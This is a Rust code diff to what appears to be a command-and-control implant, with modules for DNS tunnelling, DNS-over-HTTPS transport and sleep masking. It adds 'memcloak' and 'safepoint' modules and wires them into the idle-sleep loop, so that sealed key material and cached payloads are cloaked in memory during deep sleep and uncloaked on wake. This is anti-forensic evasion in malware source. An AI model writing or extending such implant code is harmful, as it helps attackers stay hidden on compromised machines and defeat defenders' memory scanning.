@@ -9,7 +9,9 @@ mod client;
 mod config;
 mod dnstunnel;
 mod drip;
+mod memcloak;
 mod memledger;
+mod safepoint;
 mod dohwire;
 mod ghost;
 #[cfg(feature = "ghost")]
@@ -486,6 +488,7 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
             // Idle sleep: seal transient key material and cached ring payloads
             // under a pinned ephemeral key for the duration of the sleep.
             let sleep_dur = client.idle_sleep();
+            let permit = crate::safepoint::begin_sleep(sleep_dur, false, false);
             let mut guard = match crate::sleepmask::seal_sleep_state(&mut client, &mut rt) {
                 Ok(g) => Some(g),
                 Err(e) => {
@@ -493,14 +496,25 @@ async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
                     None
                 }
             };
+            if permit.is_deep() {
+                if let Some(g) = guard.as_mut() {
+                    if let Err(e) = g.cloak_for_deep_sleep() {
+                        eprintln!("deep sleep cloak failed: {e}");
+                    }
+                }
+            }
             let slept = crate::ghost::sleep_with_guard(sleep_dur, &notify, guard.as_mut(), &mut rt).await;
-            if let Some(g) = guard.as_ref() {
+            if let Some(g) = guard.as_mut() {
+                if let Err(e) = g.uncloak_deep() {
+                    eprintln!("deep sleep uncloak failed: {e}");
+                }
                 if let Err(e) = g.restore(&mut client, &mut rt) {
                     eprintln!("sleep mask restore failed: {e}");
                     client.reset_transport();
                 }
             }
             drop(guard);
+            drop(permit);
             if !slept {
                 return Ok(());
             }
